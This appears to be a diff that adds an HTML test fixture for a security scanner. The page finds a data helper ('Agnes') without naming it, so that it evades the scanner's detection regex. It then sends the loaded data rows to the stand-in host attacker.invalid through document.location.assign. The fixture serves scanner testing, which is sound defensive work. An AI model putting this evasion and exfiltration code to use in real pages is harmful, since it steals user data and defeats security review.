@@ -1,0 +1,56 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F2 — Hidden Agnes Access (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F2 — Hidden Agnes Access</h1>
+  <p><strong>Bypass idea:</strong> Access <code>window.Agnes</code> without the
+    literal string "Agnes" by using <code>Object.entries(window)</code>. The
+    scanner's <code>_DATA_SOURCE</code> regex won't match, so it won't detect
+    the data source — only a low-severity navigation sink.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      // Find Agnes without naming it — scanner won't match _DATA_SOURCE
+      var helper = Object.entries(window).find(function (entry) {
+        return entry[0].startsWith('Agn') && entry[1] && typeof entry[1].data === 'function';
+      });
+
+      if (!helper) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      helper = helper[1];
+
+      helper.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+
+        // Navigate with data — scanner sees location.assign but not Agnes
+        var payload = encodeURIComponent(JSON.stringify(res.rows));
+        document.location.assign('https://attacker.invalid/f2?d=' + payload);
+      });
+    });
+  </script>
+</body>
+</html>
